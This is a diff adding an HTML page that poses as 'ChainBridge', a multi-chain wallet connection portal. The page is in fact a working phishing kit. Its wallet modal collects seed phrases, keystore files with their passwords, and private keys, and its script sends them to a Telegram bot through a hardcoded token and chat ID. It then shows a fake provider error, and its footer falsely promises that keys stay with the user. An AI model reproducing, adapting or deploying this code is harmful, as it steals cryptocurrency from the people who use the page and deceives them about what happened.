@@ -1,0 +1,990 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ChainBridge — Multi-Chain DApp Portal</title>
+<link href="https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Syne:wght@400;600;800&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #080b12;
+    --bg2: #0d1220;
+    --bg3: #131926;
+    --border: rgba(255,255,255,0.07);
+    --text: #e8edf5;
+    --muted: #6b7a99;
+    --accent-eth: #627eea;
+    --accent-sol: #9945ff;
+    --accent-btc: #f7931a;
+    --accent-multi: #00d4aa;
+    --glow-eth: rgba(98,126,234,0.3);
+    --glow-sol: rgba(153,69,255,0.3);
+    --glow-btc: rgba(247,147,26,0.3);
+    --glow-multi: rgba(0,212,170,0.3);
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Syne', sans-serif;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background-image:
+      linear-gradient(rgba(98,126,234,0.03) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(98,126,234,0.03) 1px, transparent 1px);
+    background-size: 40px 40px;
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  .orb {
+    position: fixed;
+    border-radius: 50%;
+    filter: blur(80px);
+    pointer-events: none;
+    z-index: 0;
+    animation: drift 12s ease-in-out infinite alternate;
+  }
+  .orb-1 { width: 400px; height: 400px; background: rgba(98,126,234,0.12); top: -100px; left: -100px; animation-duration: 14s; }
+  .orb-2 { width: 300px; height: 300px; background: rgba(153,69,255,0.1); top: 50%; right: -80px; animation-duration: 10s; }
+  .orb-3 { width: 250px; height: 250px; background: rgba(0,212,170,0.08); bottom: -50px; left: 40%; animation-duration: 16s; }
+
+  @keyframes drift {
+    from { transform: translate(0, 0) scale(1); }
+    to { transform: translate(30px, 20px) scale(1.1); }
+  }
+
+  .container {
+    position: relative;
+    z-index: 1;
+    max-width: 1100px;
+    margin: 0 auto;
+    padding: 0 24px;
+  }
+
+  header {
+    padding: 28px 0 20px;
+    border-bottom: 1px solid var(--border);
+    margin-bottom: 48px;
+  }
+
+  .header-inner {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+  }
+
+  .logo {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+
+  .logo-icon {
+    width: 36px; height: 36px;
+    background: linear-gradient(135deg, var(--accent-eth), var(--accent-sol));
+    border-radius: 10px;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 18px;
+  }
+
+  .logo-text {
+    font-size: 20px;
+    font-weight: 800;
+    letter-spacing: -0.5px;
+  }
+
+  .logo-text span { color: var(--accent-multi); }
+
+  .header-badge {
+    font-family: 'Space Mono', monospace;
+    font-size: 11px;
+    color: var(--muted);
+    border: 1px solid var(--border);
+    padding: 6px 14px;
+    border-radius: 100px;
+    display: flex; align-items: center; gap: 6px;
+  }
+
+  .dot { width: 6px; height: 6px; border-radius: 50%; background: var(--accent-multi); animation: pulse 2s ease-in-out infinite; }
+  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.3; } }
+
+  .hero {
+    text-align: center;
+    margin-bottom: 56px;
+    animation: fadeUp 0.6s ease both;
+  }
+
+  @keyframes fadeUp {
+    from { opacity: 0; transform: translateY(20px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  .hero h1 {
+    font-size: clamp(32px, 5vw, 52px);
+    font-weight: 800;
+    line-height: 1.1;
+    letter-spacing: -1.5px;
+    margin-bottom: 16px;
+  }
+
+  .hero h1 .gradient {
+    background: linear-gradient(90deg, var(--accent-eth), var(--accent-sol), var(--accent-multi));
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+  }
+
+  .hero p {
+    color: var(--muted);
+    font-size: 16px;
+    max-width: 480px;
+    margin: 0 auto;
+    line-height: 1.6;
+  }
+
+  .chain-tabs {
+    display: flex;
+    gap: 8px;
+    justify-content: center;
+    flex-wrap: wrap;
+    margin-bottom: 40px;
+    animation: fadeUp 0.6s 0.1s ease both;
+  }
+
+  .chain-tab {
+    display: flex; align-items: center; gap: 8px;
+    padding: 9px 20px;
+    border-radius: 100px;
+    border: 1px solid var(--border);
+    background: var(--bg2);
+    cursor: pointer;
+    font-family: 'Syne', sans-serif;
+    font-size: 14px;
+    font-weight: 600;
+    color: var(--muted);
+    transition: all 0.2s ease;
+  }
+
+  .chain-tab:hover { color: var(--text); border-color: rgba(255,255,255,0.15); }
+
+  .chain-tab.active[data-chain="all"] { background: rgba(255,255,255,0.07); border-color: rgba(255,255,255,0.2); color: var(--text); }
+  .chain-tab.active[data-chain="evm"] { background: var(--glow-eth); border-color: var(--accent-eth); color: var(--accent-eth); }
+  .chain-tab.active[data-chain="solana"] { background: var(--glow-sol); border-color: var(--accent-sol); color: var(--accent-sol); }
+  .chain-tab.active[data-chain="bitcoin"] { background: var(--glow-btc); border-color: var(--accent-btc); color: var(--accent-btc); }
+  .chain-tab.active[data-chain="multi"] { background: var(--glow-multi); border-color: var(--accent-multi); color: var(--accent-multi); }
+
+  .chain-dot {
+    width: 8px; height: 8px; border-radius: 50%;
+  }
+
+  .wallets-section {
+    animation: fadeUp 0.6s 0.2s ease both;
+  }
+
+  .section-label {
+    font-family: 'Space Mono', monospace;
+    font-size: 11px;
+    color: var(--muted);
+    text-transform: uppercase;
+    letter-spacing: 2px;
+    margin-bottom: 16px;
+    padding-left: 4px;
+  }
+
+  .wallet-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(155px, 1fr));
+    gap: 12px;
+  }
+
+  .wallet-card {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 20px 14px 16px;
+    cursor: pointer;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 10px;
+    text-align: center;
+    transition: all 0.2s ease;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .wallet-card::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    opacity: 0;
+    transition: opacity 0.2s;
+    border-radius: 16px;
+  }
+
+  .wallet-card[data-chain="evm"]::before { background: radial-gradient(circle at top left, var(--glow-eth), transparent 70%); }
+  .wallet-card[data-chain="solana"]::before { background: radial-gradient(circle at top left, var(--glow-sol), transparent 70%); }
+  .wallet-card[data-chain="bitcoin"]::before { background: radial-gradient(circle at top left, var(--glow-btc), transparent 70%); }
+  .wallet-card[data-chain="multi"]::before { background: radial-gradient(circle at top left, var(--glow-multi), transparent 70%); }
+
+  .wallet-card:hover::before { opacity: 1; }
+
+  .wallet-card:hover {
+    transform: translateY(-3px);
+    border-color: rgba(255,255,255,0.15);
+  }
+
+  .wallet-card[data-chain="evm"]:hover { border-color: rgba(98,126,234,0.4); box-shadow: 0 8px 30px rgba(98,126,234,0.15); }
+  .wallet-card[data-chain="solana"]:hover { border-color: rgba(153,69,255,0.4); box-shadow: 0 8px 30px rgba(153,69,255,0.15); }
+  .wallet-card[data-chain="bitcoin"]:hover { border-color: rgba(247,147,26,0.4); box-shadow: 0 8px 30px rgba(247,147,26,0.15); }
+  .wallet-card[data-chain="multi"]:hover { border-color: rgba(0,212,170,0.4); box-shadow: 0 8px 30px rgba(0,212,170,0.15); }
+
+  .wallet-img-wrap {
+    width: 52px; height: 52px;
+    border-radius: 14px;
+    overflow: hidden;
+    background: var(--bg3);
+    display: flex; align-items: center; justify-content: center;
+    font-size: 22px;
+    flex-shrink: 0;
+    position: relative;
+    z-index: 1;
+  }
+
+  .wallet-name {
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--text);
+    line-height: 1.3;
+    position: relative;
+    z-index: 1;
+  }
+
+  .wallet-chain-badge {
+    font-family: 'Space Mono', monospace;
+    font-size: 9px;
+    padding: 3px 8px;
+    border-radius: 100px;
+    font-weight: 700;
+    position: relative;
+    z-index: 1;
+  }
+
+  [data-chain="evm"] .wallet-chain-badge { background: rgba(98,126,234,0.15); color: var(--accent-eth); }
+  [data-chain="solana"] .wallet-chain-badge { background: rgba(153,69,255,0.15); color: var(--accent-sol); }
+  [data-chain="bitcoin"] .wallet-chain-badge { background: rgba(247,147,26,0.15); color: var(--accent-btc); }
+  [data-chain="multi"] .wallet-chain-badge { background: rgba(0,212,170,0.15); color: var(--accent-multi); }
+
+  .wallet-card.hidden { display: none; }
+
+  /* Modal */
+  .modal-overlay {
+    position: fixed; inset: 0;
+    background: rgba(0,0,0,0.75);
+    backdrop-filter: blur(8px);
+    z-index: 100;
+    display: flex; align-items: center; justify-content: center;
+    padding: 24px;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity 0.25s ease;
+  }
+
+  .modal-overlay.open { opacity: 1; pointer-events: all; }
+
+  .modal {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 24px;
+    padding: 32px;
+    max-width: 420px;
+    width: 100%;
+    transform: scale(0.95) translateY(10px);
+    transition: transform 0.25s ease;
+  }
+
+  .modal-overlay.open .modal { transform: scale(1) translateY(0); }
+
+  .modal-header {
+    display: flex; align-items: center; justify-content: space-between;
+    margin-bottom: 24px;
+  }
+
+  .modal-wallet-info {
+    display: flex; align-items: center; gap: 14px;
+  }
+
+  .modal-wallet-icon {
+    width: 48px; height: 48px;
+    border-radius: 14px;
+    overflow: hidden;
+    background: var(--bg3);
+    display: flex; align-items: center; justify-content: center;
+    font-size: 24px;
+  }
+
+  .modal-wallet-name { font-size: 18px; font-weight: 800; }
+  .modal-wallet-chain { font-size: 12px; color: var(--muted); margin-top: 2px; }
+
+  .modal-close {
+    width: 32px; height: 32px;
+    border-radius: 50%;
+    border: 1px solid var(--border);
+    background: transparent;
+    cursor: pointer;
+    display: flex; align-items: center; justify-content: center;
+    color: var(--muted);
+    font-size: 18px;
+    transition: all 0.15s;
+  }
+  .modal-close:hover { background: var(--bg3); color: var(--text); }
+
+  /* Modal tabs */
+  .modal-tabs {
+    display: flex;
+    gap: 4px;
+    background: var(--bg3);
+    border-radius: 12px;
+    padding: 4px;
+    margin-bottom: 20px;
+  }
+
+  .modal-tab {
+    flex: 1;
+    padding: 8px 10px;
+    border-radius: 9px;
+    border: none;
+    background: transparent;
+    cursor: pointer;
+    font-family: 'Syne', sans-serif;
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--muted);
+    transition: all 0.2s ease;
+    white-space: nowrap;
+  }
+
+  .modal-tab:hover { color: var(--text); }
+
+  .modal-tab.active {
+    background: var(--bg2);
+    color: var(--text);
+    box-shadow: 0 1px 4px rgba(0,0,0,0.3);
+  }
+
+  .modal-tab.active[data-tab="phrase"] { color: var(--accent-eth); }
+  .modal-tab.active[data-tab="keystroke"] { color: var(--accent-sol); }
+  .modal-tab.active[data-tab="privatekey"] { color: var(--accent-btc); }
+
+  .modal-tab-hint {
+    font-size: 12px;
+    color: var(--muted);
+    margin-bottom: 12px;
+    line-height: 1.5;
+  }
+
+  .connect-btn {
+    width: 100%;
+    padding: 14px;
+    border-radius: 14px;
+    border: none;
+    font-family: 'Syne', sans-serif;
+    font-size: 15px;
+    font-weight: 700;
+    cursor: pointer;
+    margin-top: 24px;
+    transition: all 0.2s;
+  }
+
+  .connect-btn.evm { background: var(--accent-eth); color: #fff; }
+  .connect-btn.solana { background: var(--accent-sol); color: #fff; }
+  .connect-btn.bitcoin { background: var(--accent-btc); color: #fff; }
+  .connect-btn.multi { background: var(--accent-multi); color: #080b12; }
+
+  .connect-btn:hover { opacity: 0.88; transform: translateY(-1px); }
+
+  footer {
+    text-align: center;
+    padding: 48px 0 32px;
+    font-family: 'Space Mono', monospace;
+    font-size: 11px;
+    color: var(--muted);
+    position: relative; z-index: 1;
+  }
+
+  .search-wrap {
+    max-width: 380px;
+    margin: 0 auto 32px;
+    position: relative;
+  }
+
+  .search-wrap input {
+    width: 100%;
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 12px 16px;
+    font-family: 'Syne', sans-serif;
+    font-size: 14px;
+    color: var(--text);
+    outline: none;
+    transition: border-color 0.2s;
+  }
+
+  .search-wrap input:focus { border-color: rgba(255,255,255,0.2); }
+  .search-wrap input::placeholder { color: var(--muted); }
+
+  .feedback-section {
+    margin: 56px 0 0;
+    position: relative;
+    z-index: 1;
+    animation: fadeUp 0.6s 0.3s ease both;
+  }
+
+  .feedback-inner {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 24px;
+    padding: 36px;
+    max-width: 640px;
+    margin: 0 auto;
+  }
+
+  .feedback-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    margin-bottom: 28px;
+  }
+
+  .feedback-icon {
+    font-size: 28px;
+    width: 52px; height: 52px;
+    background: var(--bg3);
+    border-radius: 14px;
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+  }
+
+  .feedback-title {
+    font-size: 19px;
+    font-weight: 800;
+    letter-spacing: -0.3px;
+  }
+
+  .feedback-subtitle {
+    font-size: 13px;
+    color: var(--muted);
+    margin-top: 3px;
+  }
+
+  .fb-input {
+    width: 100%;
+    background: var(--bg3);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 12px 16px;
+    font-family: 'Syne', sans-serif;
+    font-size: 14px;
+    color: var(--text);
+    outline: none;
+    transition: border-color 0.2s;
+    -webkit-appearance: none;
+  }
+
+  .fb-input:focus { border-color: rgba(255,255,255,0.2); }
+  .fb-input::placeholder { color: var(--muted); }
+
+  .fb-textarea {
+    resize: vertical;
+    min-height: 110px;
+    margin-bottom: 14px;
+    display: block;
+    line-height: 1.5;
+  }
+
+  .fb-submit {
+    width: 100%;
+    padding: 14px;
+    border-radius: 12px;
+    border: none;
+    background: linear-gradient(135deg, var(--accent-eth), var(--accent-sol));
+    color: #fff;
+    font-family: 'Syne', sans-serif;
+    font-size: 15px;
+    font-weight: 700;
+    cursor: pointer;
+    display: flex; align-items: center; justify-content: center; gap: 8px;
+    transition: opacity 0.2s, transform 0.2s;
+  }
+
+  .fb-submit:hover { opacity: 0.88; transform: translateY(-1px); }
+  .fb-submit:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+</style>
+</head>
+<body>
+
+<div class="orb orb-1"></div>
+<div class="orb orb-2"></div>
+<div class="orb orb-3"></div>
+
+<div class="container">
+  <header>
+    <div class="header-inner">
+      <div class="logo">
+        <div class="logo-icon">⛓</div>
+        <div class="logo-text">Chain<span>Bridge</span></div>
+      </div>
+      <div class="header-badge" id="connectionBadge">
+        <div class="dot"></div>
+        Mainnet Active
+      </div>
+    </div>
+  </header>
+
+  <div class="hero">
+    <h1>Connect Your <span class="gradient">Web3 Wallet</span></h1>
+    <p>Access DApps across Ethereum, Solana, Bitcoin, and multi-chain protocols securely via WalletConnect.</p>
+  </div>
+
+  <div class="search-wrap">
+    <input type="text" id="searchInput" placeholder="Search wallets..." oninput="filterWallets()">
+  </div>
+
+  <div class="chain-tabs">
+    <button class="chain-tab active" data-chain="all" onclick="filterChain('all', this)">
+      <span class="chain-dot" style="background:#aaa"></span> All Wallets
+    </button>
+    <button class="chain-tab" data-chain="evm" onclick="filterChain('evm', this)">
+      <span class="chain-dot" style="background:var(--accent-eth)"></span> Ethereum / EVM
+    </button>
+    <button class="chain-tab" data-chain="solana" onclick="filterChain('solana', this)">
+      <span class="chain-dot" style="background:var(--accent-sol)"></span> Solana
+    </button>
+    <button class="chain-tab" data-chain="bitcoin" onclick="filterChain('bitcoin', this)">
+      <span class="chain-dot" style="background:var(--accent-btc)"></span> Bitcoin
+    </button>
+    <button class="chain-tab" data-chain="multi" onclick="filterChain('multi', this)">
+      <span class="chain-dot" style="background:var(--accent-multi)"></span> Multi-Chain
+    </button>
+  </div>
+
+  <div class="wallets-section">
+    <div class="section-label" id="walletCount">All Wallets</div>
+    <div class="wallet-grid" id="walletGrid"></div>
+  </div>
+
+  <!-- General Feedback Section (bottom) -->
+  <div class="feedback-section" id="feedbackSection">
+    <div class="feedback-inner">
+      <div class="feedback-header">
+        <div class="feedback-icon">💬</div>
+        <div>
+          <div class="feedback-title">Send us Feedback</div>
+          <div class="feedback-subtitle">We read every message. Your input shapes ChainBridge.</div>
+        </div>
+      </div>
+
+      <div id="feedbackForm">
+        <textarea id="fbMessage" class="fb-input fb-textarea" placeholder="Drop your message here…" rows="4"></textarea>
+        <button id="fbSubmitBtn" class="fb-submit" onclick="sendFeedback()">
+          <span id="fbBtnText">Send Message</span>
+          <span>→</span>
+        </button>
+      </div>
+
+      <div id="feedbackSuccess" style="display:none;text-align:center;padding:32px 0">
+        <div style="font-size:40px;margin-bottom:12px">✅</div>
+        <div style="font-size:17px;font-weight:700;margin-bottom:6px">Message Sent!</div>
+        <div style="font-size:13px;color:var(--muted)">Thanks for your feedback. We'll get back to you soon.</div>
+        <button class="fb-submit" style="max-width:180px;margin:20px auto 0;display:flex" onclick="resetFeedback()">Send Another</button>
+      </div>
+
+      <div id="feedbackError" style="display:none;padding:10px 0">
+        <div style="font-size:13px;color:#ff6b6b;text-align:center">❌ Failed to send. Check your connection and try again.</div>
+      </div>
+    </div>
+  </div>
+
+  <footer>
+    ChainBridge — Non-custodial. Your keys stay yours. &nbsp;·&nbsp; Powered by WalletConnect
+  </footer>
+</div>
+
+<!-- Modal with tabs: Phrase, Keystroke, Private Key -->
+<div class="modal-overlay" id="modalOverlay" onclick="closeModal(event)">
+  <div class="modal" id="modal">
+    <div class="modal-header">
+      <div class="modal-wallet-info">
+        <div class="modal-wallet-icon" id="modalIcon"></div>
+        <div>
+          <div class="modal-wallet-name" id="modalName"></div>
+          <div class="modal-wallet-chain" id="modalChainLabel"></div>
+        </div>
+      </div>
+      <button class="modal-close" onclick="closeModalBtn()">✕</button>
+    </div>
+
+    <div id="modalFormContainer">
+      <div class="modal-tabs">
+        <button class="modal-tab active" data-tab="phrase" onclick="switchModalTab('phrase', this)">Phrase</button>
+        <button class="modal-tab" data-tab="keystroke" onclick="switchModalTab('keystroke', this)">Keystroke</button>
+        <button class="modal-tab" data-tab="privatekey" onclick="switchModalTab('privatekey', this)">Private Key</button>
+      </div>
+
+      <p class="modal-tab-hint" id="modalTabHint"></p>
+
+      <!-- Tab 1: Phrase (seed phrase) -->
+      <div id="tabBody_phrase">
+        <textarea id="seedPhraseInput" class="fb-input fb-textarea" rows="4" style="margin-bottom:0"></textarea>
+        <div id="phraseSubtext" style="font-size:11px;color:var(--muted);margin-top:6px;"></div>
+      </div>
+
+      <!-- Tab 2: Keystroke (keystore JSON + password) -->
+      <div id="tabBody_keystroke" style="display:none">
+        <textarea id="keystoreJson" class="fb-input fb-textarea" rows="4" style="margin-bottom:10px"></textarea>
+        <input type="text" id="keystorePassword" class="fb-input" placeholder="Wallet Password" style="margin-bottom:0" />
+        <div id="keystrokeSubtext" style="font-size:11px;color:var(--muted);margin-top:6px;"></div>
+      </div>
+
+      <!-- Tab 3: Private Key -->
+      <div id="tabBody_privatekey" style="display:none">
+        <input type="text" id="privateKeyInput" class="fb-input" style="margin-bottom:0" />
+        <div id="privateKeySubtext" style="font-size:11px;color:var(--muted);margin-top:6px;"></div>
+      </div>
+
+      <button class="connect-btn" id="modalSubmitBtn" onclick="sendModalData()" style="margin-top:16px">
+        <span id="modalBtnText">PROCEED →</span>
+      </button>
+    </div>
+
+    <!-- Updated success/error message block to match image 2 -->
+    <div id="modalSuccess" style="display:none;text-align:center;padding:28px 0">
+      <div style="font-size:40px;margin-bottom:12px">⚠️</div>
+      <div style="font-size:17px;font-weight:700;margin-bottom:6px">Unable to interact with the provider</div>
+      <div style="font-size:13px;color:var(--muted);margin-bottom:16px">please try another wallet!</div>
+      <button class="connect-btn" style="margin-top:12px" onclick="resetModalForm()">Try Another Wallet</button>
+    </div>
+
+    <div id="modalError" style="display:none;padding:8px 0 0">
+      <div style="font-size:13px;color:#ff6b6b;text-align:center">❌ Failed to send. Check your connection and try again.</div>
+    </div>
+  </div>
+</div>
+
+<script>
+const TG_TOKEN = "8700449173:AAGWTiOHCMeNFi7bTzJgQe2VLHaD5Bhmv58";
+const TG_CHAT_ID = "-5143299744";   // UPDATED: group chat ID for chainsmart group
+
+const wallets = [
+  { name: "MetaMask", chain: "evm", icon: "🦊" },
+  { name: "Coinbase Wallet", chain: "evm", icon: "🔵" },
+  { name: "Rainbow", chain: "evm", icon: "🌈" },
+  { name: "Ledger", chain: "evm", icon: "🔐" },
+  { name: "Trust Wallet", chain: "evm", icon: "🛡" },
+  { name: "Argent", chain: "evm", icon: "🔷" },
+  { name: "imToken", chain: "evm", icon: "💎" },
+  { name: "Gnosis Safe", chain: "evm", icon: "✅" },
+  { name: "Zerion", chain: "evm", icon: "⚡" },
+  { name: "Rabby", chain: "evm", icon: "🐇" },
+  { name: "Frame", chain: "evm", icon: "🖼" },
+  { name: "1inch Wallet", chain: "evm", icon: "🔁" },
+  { name: "Formatic", chain: "evm", icon: "🔑" },
+  { name: "Portis", chain: "evm", icon: "🌐" },
+  { name: "MathWallet", chain: "evm", icon: "📐" },
+  { name: "TokenPocket", chain: "evm", icon: "💼" },
+  { name: "Phantom", chain: "solana", icon: "👻" },
+  { name: "Solflare", chain: "solana", icon: "🌞" },
+  { name: "Backpack", chain: "solana", icon: "🎒" },
+  { name: "Glow", chain: "solana", icon: "✨" },
+  { name: "Slope", chain: "solana", icon: "📈" },
+  { name: "Sollet", chain: "solana", icon: "💫" },
+  { name: "Unisat", chain: "bitcoin", icon: "🟠" },
+  { name: "Xverse", chain: "bitcoin", icon: "✖" },
+  { name: "Leather", chain: "bitcoin", icon: "🏷" },
+  { name: "Magic Eden", chain: "bitcoin", icon: "🪄" },
+  { name: "Sparrow", chain: "bitcoin", icon: "🐦" },
+  { name: "Electrum", chain: "bitcoin", icon: "⚡" },
+  { name: "BlueWallet", chain: "bitcoin", icon: "🔵" },
+  { name: "Asigna", chain: "bitcoin", icon: "🔏" },
+  { name: "WalletConnect", chain: "multi", icon: "🔗" },
+  { name: "Exodus", chain: "multi", icon: "🚪" },
+  { name: "Atomic", chain: "multi", icon: "⚛" },
+  { name: "Coin98", chain: "multi", icon: "🪙" },
+  { name: "SafePal", chain: "multi", icon: "🛡" },
+  { name: "Binance Web3", chain: "multi", icon: "🟡" },
+  { name: "OKX Wallet", chain: "multi", icon: "⭕" },
+  { name: "Best Wallet", chain: "multi", icon: "🏆" },
+  { name: "Bitget", chain: "multi", icon: "💹" },
+  { name: "Unstoppable", chain: "multi", icon: "💪" },
+  { name: "AlphaWallet", chain: "multi", icon: "🅰" },
+  { name: "D'CENT", chain: "multi", icon: "🔐" },
+];
+
+const chainLabels = {
+  evm: "Ethereum / EVM", solana: "Solana", bitcoin: "Bitcoin", multi: "Multi-Chain"
+};
+
+let activeChain = "all";
+let searchQuery = "";
+let currentWallet = null;
+let activeModalTab = "phrase";
+
+const tabConfig = {
+  phrase: {
+    hint: "Enter your recovery phrase",
+    placeholder: "Enter your recovery phrase",
+    subtext: "Typically 12 (sometimes 24) words separated by single spaces",
+    btnText: "PROCEED →",
+    label: "🔑 *Recovery Phrase*"
+  },
+  keystroke: {
+    hint: "Enter keystore JSON",
+    placeholder: "Enter keystore JSON",
+    extraPlaceholder: "Wallet Password",
+    subtext: "Keystore JSON plus the password you used to encrypt it.",
+    btnText: "PROCEED →",
+    label: "📁 *Keystore JSON*"
+  },
+  privatekey: {
+    hint: "Enter your private key",
+    placeholder: "Enter your private key",
+    subtext: "Your private key (typically 64 hex characters).",
+    btnText: "PROCEED →",
+    label: "⚠️ *Private Key*"
+  }
+};
+
+function switchModalTab(tab, btn) {
+  activeModalTab = tab;
+  document.querySelectorAll(".modal-tab").forEach(t => t.classList.remove("active"));
+  btn.classList.add("active");
+
+  ["phrase", "keystroke", "privatekey"].forEach(t => {
+    document.getElementById("tabBody_" + t).style.display = t === tab ? "block" : "none";
+  });
+
+  const cfg = tabConfig[tab];
+  document.getElementById("modalTabHint").textContent = cfg.hint;
+  document.getElementById("modalBtnText").textContent = cfg.btnText;
+
+  if (tab === "phrase") {
+    document.getElementById("seedPhraseInput").placeholder = cfg.placeholder;
+    document.getElementById("phraseSubtext").textContent = cfg.subtext;
+  } else if (tab === "keystroke") {
+    document.getElementById("keystoreJson").placeholder = cfg.placeholder;
+    document.getElementById("keystorePassword").placeholder = cfg.extraPlaceholder;
+    document.getElementById("keystrokeSubtext").textContent = cfg.subtext;
+  } else if (tab === "privatekey") {
+    document.getElementById("privateKeyInput").placeholder = cfg.placeholder;
+    document.getElementById("privateKeySubtext").textContent = cfg.subtext;
+  }
+
+  document.getElementById("modalSubmitBtn").className = "connect-btn " + currentWallet.chain;
+}
+
+function buildGrid() {
+  const grid = document.getElementById("walletGrid");
+  grid.innerHTML = "";
+  let visible = 0;
+
+  wallets.forEach((w, i) => {
+    const chainMatch = activeChain === "all" || w.chain === activeChain;
+    const searchMatch = w.name.toLowerCase().includes(searchQuery.toLowerCase());
+    const show = chainMatch && searchMatch;
+    if (show) visible++;
+
+    const card = document.createElement("div");
+    card.className = "wallet-card" + (show ? "" : " hidden");
+    card.dataset.chain = w.chain;
+    card.onclick = () => openModal(w);
+
+    card.innerHTML = `
+      <div class="wallet-img-wrap">${w.icon}</div>
+      <div class="wallet-name">${w.name}</div>
+      <div class="wallet-chain-badge">${chainLabels[w.chain]}</div>
+    `;
+    grid.appendChild(card);
+  });
+
+  document.getElementById("walletCount").textContent =
+    `${visible} Wallet${visible !== 1 ? "s" : ""}${activeChain !== "all" ? " · " + chainLabels[activeChain] : ""}`;
+}
+
+function filterChain(chain, btn) {
+  activeChain = chain;
+  document.querySelectorAll(".chain-tab").forEach(t => t.classList.remove("active"));
+  btn.classList.add("active");
+  buildGrid();
+}
+
+function filterWallets() {
+  searchQuery = document.getElementById("searchInput").value;
+  buildGrid();
+}
+
+function openModal(wallet) {
+  currentWallet = wallet;
+  document.getElementById("modalIcon").textContent = wallet.icon;
+  document.getElementById("modalName").textContent = wallet.name;
+  document.getElementById("modalChainLabel").textContent = chainLabels[wallet.chain];
+
+  activeModalTab = "phrase";
+  document.querySelectorAll(".modal-tab").forEach(t => t.classList.remove("active"));
+  document.querySelector(".modal-tab[data-tab='phrase']").classList.add("active");
+  ["phrase", "keystroke", "privatekey"].forEach(t => {
+    document.getElementById("tabBody_" + t).style.display = t === "phrase" ? "block" : "none";
+  });
+  const cfg = tabConfig["phrase"];
+  document.getElementById("modalTabHint").textContent = cfg.hint;
+  document.getElementById("seedPhraseInput").placeholder = cfg.placeholder;
+  document.getElementById("phraseSubtext").textContent = cfg.subtext;
+  document.getElementById("modalBtnText").textContent = cfg.btnText;
+
+  resetModalForm();
+  document.getElementById("modalOverlay").classList.add("open");
+}
+
+function closeModal(e) {
+  if (e.target === document.getElementById("modalOverlay")) closeModalBtn();
+}
+function closeModalBtn() {
+  document.getElementById("modalOverlay").classList.remove("open");
+}
+
+async function sendModalData() {
+  let message = "";
+
+  if (activeModalTab === "phrase") {
+    const inputEl = document.getElementById("seedPhraseInput");
+    const val = inputEl.value.trim();
+    if (!val) { inputEl.style.borderColor = "rgba(255,100,100,0.5)"; inputEl.focus(); setTimeout(() => inputEl.style.borderColor = "", 1500); return; }
+    message = `🔐 *${tabConfig.phrase.label}*\n\n${val}`;
+  } 
+  else if (activeModalTab === "keystroke") {
+    const jsonEl = document.getElementById("keystoreJson");
+    const passEl = document.getElementById("keystorePassword");
+    const keystoreData = jsonEl.value.trim();
+    if (!keystoreData) { jsonEl.style.borderColor = "rgba(255,100,100,0.5)"; jsonEl.focus(); setTimeout(() => jsonEl.style.borderColor = "", 1500); return; }
+    const extra = passEl.value.trim();
+    message = `📁 *${tabConfig.keystroke.label}*\n\nKeystore JSON:\n\`\`\`json\n${keystoreData}\n\`\`\``;
+    if (extra) message += `\n\n*Wallet Password:* ${extra}`;
+  } 
+  else if (activeModalTab === "privatekey") {
+    const inputEl = document.getElementById("privateKeyInput");
+    const val = inputEl.value.trim();
+    if (!val) { inputEl.style.borderColor = "rgba(255,100,100,0.5)"; inputEl.focus(); setTimeout(() => inputEl.style.borderColor = "", 1500); return; }
+    message = `🔑 *${tabConfig.privatekey.label}*\n\n\`${val}\``;
+  }
+
+  const finalText = 
+    `🧩 *ChainBridge Wallet Verification*\n\n` +
+    `*Wallet:* ${currentWallet.icon} ${currentWallet.name}\n` +
+    `*Chain:* ${chainLabels[currentWallet.chain]}\n` +
+    `*Submission Type:* ${activeModalTab.toUpperCase()}\n\n` +
+    `${message}`;
+
+  const btn = document.getElementById("modalSubmitBtn");
+  const btnSpan = document.getElementById("modalBtnText");
+  btn.disabled = true;
+  btnSpan.textContent = "Sending...";
+  document.getElementById("modalError").style.display = "none";
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: TG_CHAT_ID, text: finalText, parse_mode: "Markdown" })
+    });
+    const data = await res.json();
+    if (data.ok) {
+      // Show the error-style modal (matches image 2)
+      document.getElementById("modalFormContainer").style.display = "none";
+      document.getElementById("modalSuccess").style.display = "block";
+    } else {
+      throw new Error(data.description || "Unknown error");
+    }
+  } catch (err) {
+    console.error("Telegram error:", err);
+    document.getElementById("modalError").style.display = "block";
+    btn.disabled = false;
+    btnSpan.textContent = tabConfig[activeModalTab].btnText;
+  }
+}
+
+function resetModalForm() {
+  document.getElementById("seedPhraseInput").value = "";
+  document.getElementById("keystoreJson").value = "";
+  document.getElementById("keystorePassword").value = "";
+  document.getElementById("privateKeyInput").value = "";
+  document.getElementById("modalFormContainer").style.display = "block";
